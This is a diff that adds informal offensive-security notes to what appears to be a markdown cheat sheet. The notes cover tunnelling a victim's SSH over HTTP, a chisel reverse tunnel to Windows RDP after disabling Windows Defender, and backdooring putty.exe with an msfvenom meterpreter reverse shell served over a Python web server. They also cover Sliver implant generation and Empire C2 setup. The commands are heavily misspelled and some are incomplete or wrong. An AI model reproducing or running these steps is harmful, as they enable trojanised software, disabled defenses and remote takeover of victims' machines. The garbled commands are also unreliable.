@@ -210,5 +210,70 @@ for telnet
 set STOP_NO_SUCCESS true
 run
 ```
+```bash
+HTTP TUNNELING
+apt install http tunnel , ufw , open_ssh-server -yy
+ssh victimuser@victeamip
+sudo ufw enable 
+sudo ss -tnlp | grep 22
+sudo ufw deny 22/tcp
+sudo ufw allow 8080/tcp
+## attcher machene
+htc -F 3333 ip:8080
+## in victeam machane
+hts -F localhost:22 8080
+## attcher machnae 
+ssh -p 3333 user@ip
+###FOR WINDOWS
+sudo apt install golang-go
+install chisel from github curl comand
+/usr/local/bin/chisel
+chisel server --port 8080 --reverse
+## in windows steps
+sercah - win sequrity - virus and thret protection off
+go to browser serch 
+chisel - download latest version
+go to c://drive - creat tools folder and paste it 
+cd tools
+chisel.exe client <kali ip>:8080 R:8080:local host:3389
+new cmd c:/windows/system32/config term servise ............
+##in kali
+apt install reminia
+open - rdp - localhost:8888 - serch 
+```
+```bash
+in kali install putty.exe
+msfvenom -a x64 --platform windows -x putty.exe -k -p windows/x64/meterpeter/reverse_tcp LHOST=  LPORT=9999 -f exe -o putty1.exe
+python3 -m http.server 8080
+download in windows
+msfvenom 
+use /exploit/multi/handler
+set payload /windows/x64/meterpreter/revers_tcp
+set LHOST
+set LPORT
+run
+------------------------------
+#####using selver
+apt installl selver -y
+jobs
+silver >mtls LHOST 0.0.0.0 lport 5555
+selver > genarate --mtls ip:port --os windows --arch amd64 --save /home/kali/download
+python3 -m http.server:8080
+download in windows and run 
+sessions
+use sesion <id>
+apt install powershell-empire -y
+powershell -empire server 
+git clone --recursive https://......./empire.git
+sudo chown -R kali /home/kali/.config/empire /home/kali/.local/share/empire
+./setup.sh
+.ps-empire server --clean
+.ps-empire server
+open http://
+empireadmin
+password123
+creat - http-test bind 0.0.0.0
+stagers -... download 
+```
 
 
